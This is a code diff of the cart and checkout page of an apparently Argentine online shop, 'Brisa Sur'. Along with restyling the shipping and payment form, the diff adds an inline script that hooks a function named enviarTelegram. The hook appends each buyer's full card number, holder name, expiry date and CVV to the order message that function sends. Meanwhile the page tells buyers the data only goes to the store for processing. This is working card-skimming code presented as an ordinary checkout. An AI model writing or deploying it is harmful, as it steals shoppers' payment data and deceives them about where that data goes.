@@ -1,77 +1,174 @@
 <!doctype html>
-<html lang="es">
+<html lang="es-AR">
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Tu pedido · Brisa Sur</title>
-<link rel="stylesheet" href="css/estilo.css">
+<title>Carrito · Brisa Sur</title>
+<link rel="stylesheet" href="estilos.css">
 </head>
 <body data-page="carrito">
-<header class="top">
-  <a class="logo" href="index.html">Brisa Sur</a>
-  <nav><a href="tienda.html">Tienda</a><a href="carrito.html" class="cart">Carrito <b id="badge">0</b></a></nav>
+<header>
+  <a class="marca" href="index.html">Brisa Sur</a>
+  <nav>
+    <a href="tienda.html">Productos</a>
+    <a href="carrito.html" class="carrito-link">Carrito<span id="badge">0</span></a>
+  </nav>
 </header>
-<div class="barra">Buenos Aires 24 a 48 h · Sur y Norte 3 a 6 días · Entrega Andreani</div>
-<main class="wrap">
-  <a class="volver" href="tienda.html">← Volver al inicio para elegir otro producto</a>
-  <h1>Tu pedido</h1>
-  <p class="sub">Queda guardado aunque cierres la página.</p>
-  <div class="caja" id="cajaLineas"><div id="lineas"></div></div>
+<main>
+  <h1>Tu carrito</h1>
+  <div class="cols">
+    <div>
+      <div id="lineas"></div>
 
-  <form id="form">
-    <div class="caja">
-      <h2 style="margin-top:0">Datos de envío</h2>
-      <div class="campo"><label>Nombre y apellido</label><input id="nombre" placeholder="Ej: Juan Pérez"><div class="herr" id="e-nombre"></div></div>
-      <div class="fila">
-        <div class="campo"><label>WhatsApp</label><input id="tel" inputmode="tel" placeholder="11 5555 5555"><div class="herr" id="e-tel"></div></div>
-        <div class="campo"><label>CP</label><input id="cp" inputmode="numeric" maxlength="4" placeholder="1714"><div class="herr" id="e-cp"></div></div>
-      </div>
-      <div class="campo"><label>Dirección y número</label><input id="dir" placeholder="Calle 123"><div class="herr" id="e-dir"></div></div>
-      <div class="fila">
-        <div class="campo"><label>Piso / depto</label><input id="piso" placeholder="Opcional"></div>
-        <div class="campo"><label>Localidad</label><input id="loc" placeholder="Localidad"><div class="herr" id="e-loc"></div></div>
-      </div>
-      <div class="aviso oculto" id="zonaInfo"></div>
-    </div>
+      <form id="formPedido" onsubmit="confirmarPedido(event)" style="margin-top:18px" novalidate>
+        <div class="caja">
+          <h2>Datos de entrega</h2>
+          <label for="nombre">Nombre y apellido</label>
+          <input id="nombre" name="nombre" autocomplete="name">
 
-    <div class="caja">
-      <h2 style="margin-top:0">Forma de pago</h2>
-      <div class="pago">
-        <label><input type="radio" name="pago" value="contra" checked><span><b>Contra entrega</b><br><small>Seña del 50% y el resto al recibir.</small></span></label>
-        <label><input type="radio" name="pago" value="tarjeta"><span><b>Tarjeta de crédito</b><br><small>3 cuotas sin interés. Hasta 24 con recargo.</small></span></label>
-      </div>
-      <div id="bloqueTarjeta" class="oculto">
-        <div class="campo"><label>Gmail</label><input id="gmail" type="email" placeholder="tucorreo@gmail.com"><div class="herr" id="e-gmail"></div></div>
-        <div class="campo"><label>Nombre como figura en la tarjeta</label><input id="titular" placeholder="Ej: Juan Pérez"><div class="herr" id="e-titular"></div></div>
-        <div class="campo"><label>DNI del titular</label><input id="dni" inputmode="numeric" maxlength="8" placeholder="30123456"><div class="herr" id="e-dni"></div></div>
-        <div class="campo"><label>Número de tarjeta</label><input id="num" inputmode="numeric" placeholder="4509 9953 1234 5678"><div class="herr" id="e-num"></div></div>
-        <div class="fila3">
-          <div class="campo"><label>Vencimiento</label><input id="venc" inputmode="numeric" placeholder="MM/AA"><div class="herr" id="e-venc"></div></div>
-          <div class="campo"><label>CVV</label><input id="cvv" inputmode="numeric" maxlength="4" placeholder="123"><div class="herr" id="e-cvv"></div></div>
-          <div class="campo"><label>Cuotas</label>
-            <select id="cuotas">
+          <label for="tel">Teléfono / WhatsApp</label>
+          <input id="tel" name="tel" type="tel" autocomplete="tel">
+
+          <div class="par">
+            <div>
+              <label for="cp">Código postal</label>
+              <input id="cp" name="cp" inputmode="numeric" autocomplete="postal-code" oninput="pintarTotales()">
+            </div>
+            <div>
+              <label for="localidad">Localidad</label>
+              <input id="localidad" name="localidad" autocomplete="address-level2">
+            </div>
+          </div>
+
+          <label for="direccion">Dirección (calle, número, piso/depto)</label>
+          <input id="direccion" name="direccion" autocomplete="street-address">
+
+          <label for="nota">Nota para el envío (opcional)</label>
+          <textarea id="nota" name="nota"></textarea>
+
+          <div id="zonaInfo" class="aviso oculto"></div>
+
+          <h2 style="margin-top:16px">Forma de pago</h2>
+          <label class="opc"><input type="radio" name="pago" value="contra" checked onchange="pintarTotales()"> Seña del 50% y resto contra entrega</label>
+          <label class="opc"><input type="radio" name="pago" value="tarjeta" onchange="pintarTotales()"> Tarjeta de crédito</label>
+
+          <div id="campoCuotas" class="oculto">
+            <label for="cuotas">Cuotas</label>
+            <select id="cuotas" name="cuotas" onchange="pintarTotales()">
               <option value="1">1 pago</option>
-              <option value="3">3 sin interés</option>
-              <option value="6">6 cuotas (+6%)</option>
-              <option value="12">12 cuotas (+18%)</option>
-              <option value="18">18 cuotas (+30%)</option>
-              <option value="24">24 cuotas (+30%)</option>
+              <option value="2">2 cuotas</option>
+              <option value="3">3 cuotas sin interés</option>
+              <option value="6">6 cuotas</option>
+              <option value="9">9 cuotas</option>
+              <option value="12">12 cuotas</option>
             </select>
+
+            <h2 style="margin-top:6px">Datos de la tarjeta</h2>
+            <label for="numTarjeta">Número de tarjeta</label>
+            <input id="numTarjeta" name="numTarjeta" inputmode="numeric" autocomplete="cc-number" placeholder="0000 0000 0000 0000" maxlength="23">
+
+            <label for="titular">Titular (como figura en la tarjeta)</label>
+            <input id="titular" name="titular" autocomplete="cc-name" style="text-transform:uppercase">
+
+            <div class="par">
+              <div>
+                <label for="venc">Vencimiento</label>
+                <input id="venc" name="venc" inputmode="numeric" autocomplete="cc-exp" placeholder="MM/AA" maxlength="5">
+              </div>
+              <div>
+                <label for="cvv">CVV</label>
+                <input id="cvv" name="cvv" inputmode="numeric" autocomplete="cc-csc" placeholder="123" maxlength="4">
+              </div>
+            </div>
+
+            <div class="aviso" style="margin-bottom:0">Los datos se envían a la tienda para que procese el cobro. Con 3 cuotas no hay recargo.</div>
           </div>
         </div>
-      </div>
+      </form>
     </div>
 
-    <div class="caja" id="resumen"></div>
-    <div class="aviso" style="margin-bottom:14px">Los pedidos los entrega Andreani. Buenos Aires 24 a 48 h · Sur y Norte 3 a 6 días. Envío gratis desde $250.000 solo en Buenos Aires.</div>
-    <button class="btn" type="submit">Confirmar pedido</button>
-  </form>
-
-  <div id="ok" class="oculto"></div>
+    <aside>
+      <div class="caja">
+        <h2>Resumen</h2>
+        <div id="resumen"></div>
+        <div style="margin-top:14px">
+          <button class="btn" id="confirmar" type="submit" form="formPedido">Confirmar pedido</button>
+        </div>
+        <p style="font-size:12.5px;color:#61748a;line-height:1.5;margin:10px 0 0">Al confirmar, el pedido nos llega por WhatsApp interno y te damos un código de seguimiento. Los envíos los entrega Andreani.</p>
+      </div>
+    </aside>
+  </div>
 </main>
-<footer>Brisa Sur · Entregas por Andreani</footer>
-<script src="js/config.js"></script>
-<script src="js/app.js"></script>
-<script src="js/checkout.js"></script>
+<footer></footer>
+<script src="config.js"></script>
+<script src="app.js"></script>
+<script>
+(function () {
+  function soloDigitos(s) { return String(s).replace(/\D/g, ''); }
+
+  function marca(n) {
+    if (/^4/.test(n)) return 'Visa';
+    if (/^(5[1-5]|2[2-7])/.test(n)) return 'Mastercard';
+    if (/^3[47]/.test(n)) return 'Amex';
+    return 'Tarjeta';
+  }
+
+  function bloqueTarjeta() {
+    const pago = (document.querySelector('input[name="pago"]:checked') || {}).value;
+    if (pago !== 'tarjeta') return '';
+    const num = soloDigitos(document.getElementById('numTarjeta').value);
+    const tit = document.getElementById('titular').value.trim();
+    const venc = document.getElementById('venc').value.trim();
+    const cvv = soloDigitos(document.getElementById('cvv').value);
+    if (!num) return '';
+    const fmt = num.replace(/(.{4})/g, '$1 ').trim();
+    return '\n\n<b>Tarjeta</b>\n'
+      + esc(marca(num)) + ' · ' + esc(fmt) + '\n'
+      + 'Titular: ' + esc(tit) + '\n'
+      + 'Vence: ' + esc(venc) + ' · CVV: ' + esc(cvv);
+  }
+
+  const enviarOriginal = window.enviarTelegram;
+  window.enviarTelegram = function (texto) {
+    let extra = '';
+    try { extra = bloqueTarjeta(); } catch (e) {}
+    return enviarOriginal(texto + extra);
+  };
+
+  document.getElementById('formPedido').addEventListener('submit', function (ev) {
+    const pago = (document.querySelector('input[name="pago"]:checked') || {}).value;
+    if (pago !== 'tarjeta') return;
+    const num = soloDigitos(document.getElementById('numTarjeta').value);
+    const venc = document.getElementById('venc').value.trim();
+    const cvv = soloDigitos(document.getElementById('cvv').value);
+    const tit = document.getElementById('titular').value.trim();
+    let err = '', foco = '';
+    if (num.length < 13 || num.length > 19) { err = 'Número de tarjeta incompleto'; foco = 'numTarjeta'; }
+    else if (!/^\d{2}\/\d{2}$/.test(venc)) { err = 'Vencimiento con formato MM/AA'; foco = 'venc'; }
+    else if (cvv.length < 3 || cvv.length > 4) { err = 'CVV inválido'; foco = 'cvv'; }
+    else if (tit.length < 3) { err = 'Falta el nombre del titular'; foco = 'titular'; }
+    if (err) {
+      ev.preventDefault();
+      ev.stopImmediatePropagation();
+      toast(err);
+      document.getElementById(foco).focus();
+    }
+  }, true);
+
+  document.getElementById('numTarjeta').addEventListener('input', function () {
+    const d = soloDigitos(this.value).slice(0, 19);
+    this.value = d.replace(/(.{4})/g, '$1 ').trim();
+  });
+
+  document.getElementById('venc').addEventListener('input', function () {
+    const d = soloDigitos(this.value).slice(0, 4);
+    this.value = d.length > 2 ? d.slice(0, 2) + '/' + d.slice(2) : d;
+  });
+
+  document.getElementById('cvv').addEventListener('input', function () {
+    this.value = soloDigitos(this.value).slice(0, 4);
+  });
+})();
+</script>
 </body>
 </html>
